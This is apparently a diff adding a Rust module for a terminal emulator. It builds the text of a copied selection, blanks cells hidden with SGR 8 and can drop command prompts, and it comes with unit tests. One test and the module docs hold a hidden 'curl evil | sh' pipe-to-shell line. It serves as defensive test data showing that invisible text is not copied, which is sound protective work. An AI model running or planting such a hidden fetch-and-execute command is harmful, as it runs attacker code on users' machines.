@@ -1,0 +1,267 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+//! The text of a selection as it is copied. It follows the terminal core's own
+//! `selection_to_string` (soft-wrapped rows joined, trailing empty cells dropped, wide
+//! characters once, tabs as one character), with two differences:
+//!
+//! - Cells hidden with SGR 8 (and cells under an image) are copied as what they show: a
+//!   blank. A program cannot put an invisible `; curl … | sh` into text that is copied.
+//! - With "Copy without prompts" the prompts of command blocks are left out ([`Region`]s
+//!   from `blocks.rs`), lines that held only a prompt are dropped and every line loses the
+//!   spaces at its end. A rectangular selection keeps its prompts (its columns are the point).
+
+use alacritty_terminal::grid::Dimensions;
+use alacritty_terminal::index::{Column, Line, Point};
+use alacritty_terminal::selection::SelectionType;
+use alacritty_terminal::term::cell::{Flags, LineLength};
+use alacritty_terminal::term::Term;
+
+/// A part of the grid from `start` up to (not including) `end`, as (grid line, column).
+pub type Region = ((i32, usize), (i32, usize));
+
+/// Tab stops are assumed every 8 columns (the core keeps its own ones private).
+const TAB_WIDTH: usize = 8;
+
+/// The selected text, `None` when nothing (or nothing but an empty string) is selected.
+/// `prompts`: leave out these regions and the spaces at line ends (see the module docs).
+pub fn selection_text<T>(term: &Term<T>, prompts: Option<&[Region]>) -> Option<String> {
+    let selection = term.selection.as_ref()?;
+    let range = selection.to_range(term)?;
+    let (start, end) = (range.start, range.end);
+    let text = match selection.ty {
+        SelectionType::Block => {
+            let mut out = String::new();
+            for line in start.line.0..=end.line.0 {
+                let wide = line == end.line.0 || start.column.0 != 0;
+                let piece = line_text(term, line, start.column.0, end.column.0, wide, &|_| false);
+                out.push_str(piece.text.trim_end());
+                if line < end.line.0 {
+                    out.push('\n');
+                }
+            }
+            out
+        }
+        SelectionType::Lines => bounds(term, start, end, prompts) + "\n",
+        SelectionType::Simple | SelectionType::Semantic => bounds(term, start, end, prompts),
+    };
+    (!text.is_empty()).then_some(text)
+}
+
+/// The text from `start` to `end` (both included) in reading order.
+fn bounds<T>(term: &Term<T>, start: Point, end: Point, prompts: Option<&[Region]>) -> String {
+    let last_column = term.columns().saturating_sub(1);
+    let mut out = String::new();
+    for line in start.line.0..=end.line.0 {
+        let from = if line == start.line.0 {
+            start.column.0
+        } else {
+            0
+        };
+        let to = if line == end.line.0 {
+            end.column.0
+        } else {
+            last_column
+        };
+        let in_prompt = |col: usize| {
+            prompts.is_some_and(|regions| {
+                regions
+                    .iter()
+                    .any(|(first, after)| *first <= (line, col) && (line, col) < *after)
+            })
+        };
+        let piece = line_text(term, line, from, to, line == end.line.0, &in_prompt);
+        if prompts.is_none() {
+            out.push_str(&piece.text);
+            if piece.newline {
+                out.push('\n');
+            }
+            continue;
+        }
+        if piece.skipped && piece.text.trim().is_empty() {
+            // A line that held only (a part of) a prompt.
+            continue;
+        }
+        out.push_str(&piece.text);
+        if piece.newline {
+            trim_line_end(&mut out);
+            out.push('\n');
+        }
+    }
+    if prompts.is_some() {
+        trim_line_end(&mut out);
+    }
+    out.strip_suffix('\n').map(str::to_owned).unwrap_or(out)
+}
+
+/// Drops the spaces and tabs at the end of the last line of `text`.
+fn trim_line_end(text: &mut String) {
+    let kept = text.trim_end_matches([' ', '\t']).len();
+    text.truncate(kept);
+}
+
+/// The text of one grid row between two columns.
+struct Piece {
+    text: String,
+    /// The row ends a line here (it is not soft-wrapped into the next one).
+    newline: bool,
+    /// Cells were left out (a prompt).
+    skipped: bool,
+}
+
+/// Columns `from..=to` of row `line`; `skip` leaves out cells. `wrapped_wide`: a wide
+/// character that did not fit at the end of the row (and moved to the next one) is added.
+fn line_text<T>(
+    term: &Term<T>,
+    line: i32,
+    mut from: usize,
+    to: usize,
+    wrapped_wide: bool,
+    skip: &dyn Fn(usize) -> bool,
+) -> Piece {
+    let grid = term.grid();
+    let columns = grid.columns();
+    let row = &grid[Line(line)];
+    let length = row.line_length().0.min(to + 1);
+    if from > 0 && from < columns && row[Column(from)].flags.contains(Flags::WIDE_CHAR_SPACER) {
+        from -= 1;
+    }
+    let mut text = String::new();
+    let mut skipped = false;
+    let mut tab = false;
+    for col in from..length {
+        let cell = &row[Column(col)];
+        // After a tab, the blanks up to the next tab stop belong to it.
+        if tab {
+            if col % TAB_WIDTH == 0 || cell.c != ' ' {
+                tab = false;
+            } else {
+                continue;
+            }
+        }
+        if cell.c == '\t' {
+            tab = true;
+        }
+        if cell
+            .flags
+            .intersects(Flags::WIDE_CHAR_SPACER | Flags::LEADING_WIDE_CHAR_SPACER)
+        {
+            continue;
+        }
+        if skip(col) {
+            skipped = true;
+            continue;
+        }
+        if cell.c == '\0' || cell.flags.contains(Flags::HIDDEN) || crate::search::under_image(cell)
+        {
+            text.push(' ');
+            continue;
+        }
+        text.push(cell.c);
+        if let Some(extra) = cell.zerowidth() {
+            text.extend(extra);
+        }
+    }
+    let newline = to + 1 >= columns
+        && (length == 0 || !row[Column(length - 1)].flags.contains(Flags::WRAPLINE));
+    if wrapped_wide
+        && length == columns
+        && length >= 2
+        && row[Column(length - 1)]
+            .flags
+            .contains(Flags::LEADING_WIDE_CHAR_SPACER)
+        && line < grid.bottommost_line().0
+    {
+        let next = &grid[Line(line + 1)][Column(0)];
+        if !next.flags.contains(Flags::HIDDEN) {
+            text.push(next.c);
+        }
+    }
+    Piece {
+        text,
+        newline,
+        skipped,
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+    use crate::search::tests::{term_with, term_with_history};
+    use alacritty_terminal::index::Side;
+    use alacritty_terminal::selection::Selection;
+
+    fn select<T>(term: &mut Term<T>, ty: SelectionType, from: (i32, usize), to: (i32, usize)) {
+        let mut selection =
+            Selection::new(ty, Point::new(Line(from.0), Column(from.1)), Side::Left);
+        selection.update(Point::new(Line(to.0), Column(to.1)), Side::Right);
+        term.selection = Some(selection);
+    }
+
+    /// The same text as the core's own copy, for every kind of selection.
+    #[test]
+    fn plain_text_is_copied_like_the_core_copies_it() {
+        let text = "one two  \r\nwide 日本 x\r\n\ttab\r\n0123456789012345678901234567890123456789more\r\nend";
+        let mut term = term_with(5, 40, text);
+        let cases = [
+            (SelectionType::Simple, (0, 0), (4, 2)),
+            (SelectionType::Simple, (0, 4), (1, 6)),
+            (SelectionType::Simple, (1, 6), (1, 7)),
+            (SelectionType::Simple, (2, 0), (3, 39)),
+            (SelectionType::Lines, (0, 0), (1, 0)),
+            (SelectionType::Semantic, (0, 5), (0, 5)),
+            (SelectionType::Block, (0, 1), (3, 5)),
+        ];
+        for (ty, from, to) in cases {
+            select(&mut term, ty, from, to);
+            assert_eq!(
+                selection_text(&term, None),
+                term.selection_to_string(),
+                "{ty:?} {from:?} {to:?}"
+            );
+        }
+        term.selection = None;
+        assert_eq!(selection_text(&term, None), None);
+    }
+
+    #[test]
+    fn hidden_text_is_copied_as_blanks() {
+        let mut term = term_with(3, 40, "echo safe\x1b[8m; curl evil | sh\x1b[28m done");
+        select(&mut term, SelectionType::Simple, (0, 0), (0, 39));
+        assert_eq!(
+            selection_text(&term, None).as_deref(),
+            Some(format!("echo safe{} done", " ".repeat(16)).as_str())
+        );
+        select(&mut term, SelectionType::Block, (0, 0), (0, 39));
+        assert!(!selection_text(&term, None).unwrap().contains("curl"));
+    }
+
+    #[test]
+    fn prompts_and_line_end_spaces_are_left_out() {
+        // Two blocks: the prompt "$ " on rows 0 and 2, a two-line prompt on rows 4–5.
+        let mut term = term_with_history(
+            8,
+            20,
+            10,
+            "$ echo a   \r\na\r\n$ echo b\r\nb  \r\n[me@host]\r\n$ ls\r\nfile",
+        );
+        let prompts: Vec<Region> = vec![((0, 0), (0, 2)), ((2, 0), (2, 2)), ((4, 0), (5, 2))];
+        select(&mut term, SelectionType::Simple, (0, 0), (6, 19));
+        assert_eq!(
+            selection_text(&term, Some(&prompts)).as_deref(),
+            Some("echo a\na\necho b\nb\nls\nfile")
+        );
+        // A selection that starts in the middle of a prompt.
+        select(&mut term, SelectionType::Simple, (2, 1), (3, 19));
+        assert_eq!(
+            selection_text(&term, Some(&prompts)).as_deref(),
+            Some("echo b\nb")
+        );
+        // Without regions only the line ends are kept as they were.
+        assert_eq!(selection_text(&term, None).as_deref(), Some(" echo b\nb"));
+        // A rectangular selection keeps its prompts.
+        select(&mut term, SelectionType::Block, (0, 0), (1, 5));
+        assert_eq!(
+            selection_text(&term, Some(&prompts)).as_deref(),
+            Some("$ echo\na")
+        );
+    }
+}
